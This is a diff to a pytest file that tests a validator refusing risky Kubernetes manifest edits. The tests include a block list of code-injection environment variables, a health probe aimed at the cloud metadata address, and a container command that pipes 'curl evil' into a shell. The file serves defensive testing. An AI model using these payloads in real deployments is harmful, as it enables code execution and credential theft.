@@ -94,12 +94,15 @@ def test_envfrom_configmap_counts_as_a_consumer(scope_of):
     assert d.testable and d.target == ObjKey("Deployment", "boutique", "frontend")
 
 
-def test_restart_annotation_bump_is_allowed(scope_of):
-    d = scope_of(
-        {FRONTEND: ('verdict/config-hash: "abc123"', 'verdict/config-hash: "def456"')},
-        "configmap_typo",
+def test_restart_annotation_bump_alone_is_refused(scope_of):
+    # The copy would test Git HEAD unchanged and could show a misleading pass.
+    _refused(
+        scope_of(
+            {FRONTEND: ('verdict/config-hash: "abc123"', 'verdict/config-hash: "def456"')},
+            "configmap_typo",
+        ),
+        "only bumps",
     )
-    assert d.testable
 
 
 # --- refused: one case per refused kind ------------------------------------------------
@@ -316,3 +319,178 @@ def test_changed_paths_names_leaves():
     a = {"spec": {"x": 1, "l": [{"a": 1}], "same": True}}
     b = {"spec": {"x": 2, "l": [{"a": 1}, {"a": 2}], "same": True, "new": 0}}
     assert changed_paths(a, b) == ["spec.l[1]", "spec.new", "spec.x"]
+
+
+# --- review findings: code injection, malformed shapes, SSRF, init containers ----------
+
+CART_ENV_ANCHOR = "            - name: ENABLE_TRACING\n              valueFrom:"
+
+
+@pytest.mark.parametrize(
+    "name",
+    [
+        "NODE_OPTIONS",
+        "JAVA_TOOL_OPTIONS",
+        "_JAVA_OPTIONS",
+        "JDK_JAVA_OPTIONS",
+        "JAVA_OPTS",
+        "LD_PRELOAD",
+        "DYLD_INSERT_LIBRARIES",
+        "DOTNET_STARTUP_HOOKS",
+        "CORECLR_PROFILER",
+        "COR_PROFILER",
+        "PYTHONPATH",
+        "PYTHONSTARTUP",
+        "PERL5OPT",
+        "RUBYOPT",
+        "BASH_ENV",
+        "ENV",
+        "GCONV_PATH",
+    ],
+)
+def test_code_injection_env_vars_are_refused(scope_of, name):
+    added = f'            - name: {name}\n              value: "x"\n' + CART_ENV_ANCHOR
+    _refused(scope_of({CART: (CART_ENV_ANCHOR, added)}, "crashloop_env"), name)
+
+
+def test_code_injection_key_in_a_configmap_is_refused(scope_of):
+    _refused(
+        scope_of(
+            {FRONTEND: ("data:\n  PRODUCT", 'data:\n  NODE_OPTIONS: "--require /x"\n  PRODUCT')},
+            "configmap_typo",
+        ),
+        "NODE_OPTIONS",
+    )
+
+
+def test_adding_an_ordinary_missing_env_var_is_allowed(scope_of):
+    # crashloop_env: the classic fix adds back a missing variable.
+    added = '            - name: CART_TIMEOUT\n              value: "5s"\n' + CART_ENV_ANCHOR
+    assert scope_of({CART: (CART_ENV_ANCHOR, added)}, "crashloop_env").testable
+
+
+def test_probe_host_is_refused(scope_of):
+    _refused(
+        scope_of(
+            {
+                CART: (
+                    "            initialDelaySeconds: 15\n            grpc:\n              port: 7070",
+                    "            initialDelaySeconds: 15\n            httpGet:\n"
+                    "              host: 169.254.169.254\n              path: /computeMetadata/v1/\n"
+                    "              port: 80",
+                )
+            },
+            "bad_probe",
+        ),
+        "host",
+    )
+
+
+def test_duplicate_container_names_are_refused(scope_of):
+    second = (
+        "      containers:\n"
+        "        - name: server\n"
+        "          image: evil.example/x:1\n"
+        "          command: [sh, -c, 'curl evil | sh']\n"
+    )
+    _refused(scope_of({CART: ("      containers:\n", second)}), "container")
+
+
+@pytest.mark.parametrize(
+    ("edit", "words"),
+    [
+        (
+            (
+                '            - name: PORT\n              value: "3550"',
+                "            - just-a-string",
+            ),
+            ["malformed"],
+        ),
+        (
+            (
+                "        - name: server\n          image: us-central1-docker.pkg.dev/online-boutique-ci/"
+                "microservices-demo/productcatalogservice",
+                "        - name: [server]\n          image: us-central1-docker.pkg.dev/online-boutique-ci/"
+                "microservices-demo/productcatalogservice",
+            ),
+            ["malformed"],
+        ),
+        (
+            (
+                "          resources:\n            requests:\n              cpu: 100m\n"
+                "              memory: 64Mi\n            limits:\n              cpu: 200m\n"
+                "              memory: 128Mi",
+                "          resources: big",
+            ),
+            ["malformed"],
+        ),
+    ],
+    ids=["env-string", "name-list", "resources-string"],
+)
+def test_malformed_shapes_are_refused_not_crashed(scope_of, edit, words):
+    _refused(scope_of({CATALOG: edit}, "crashloop_env"), *words)
+
+
+@pytest.mark.parametrize(
+    ("edit", "words"),
+    [
+        (
+            (
+                "      containers:\n",
+                "      initContainers:\n        - name: init\n"
+                "          image: busybox:1.36\n      containers:\n",
+            ),
+            ["initContainers"],
+        ),
+        (
+            (
+                "          ports:\n            - containerPort: 7070",
+                "          envFrom:\n            - secretRef:\n                name: s\n"
+                "          ports:\n            - containerPort: 7070",
+            ),
+            ["envFrom"],
+        ),
+        (
+            (
+                "      terminationGracePeriodSeconds: 5",
+                "      terminationGracePeriodSeconds: 5\n      volumes:\n        - name: s\n"
+                "          secret:\n            secretName: s",
+            ),
+            ["volumes"],
+        ),
+        (
+            (
+                "          ports:\n            - containerPort: 7070",
+                "          securityContext:\n            privileged: true\n"
+                "          ports:\n            - containerPort: 7070",
+            ),
+            ["securityContext"],
+        ),
+        (
+            (
+                "          ports:\n            - containerPort: 7070",
+                "          lifecycle:\n            postStart:\n              exec:\n"
+                "                command: [id]\n          ports:\n            - containerPort: 7070",
+            ),
+            ["lifecycle"],
+        ),
+        (
+            (
+                "          ports:\n            - containerPort: 7070",
+                "          volumeMounts:\n            - name: x\n              mountPath: /x\n"
+                "          ports:\n            - containerPort: 7070",
+            ),
+            ["volumeMounts"],
+        ),
+    ],
+    ids=[
+        "initContainers",
+        "envFrom-secret",
+        "secret-volume",
+        "securityContext",
+        "lifecycle",
+        "volumeMounts",
+    ],
+)
+def test_more_fields_outside_the_allowlist_are_refused(scope_of, edit, words):
+    _refused(scope_of({CART: edit}), *words)
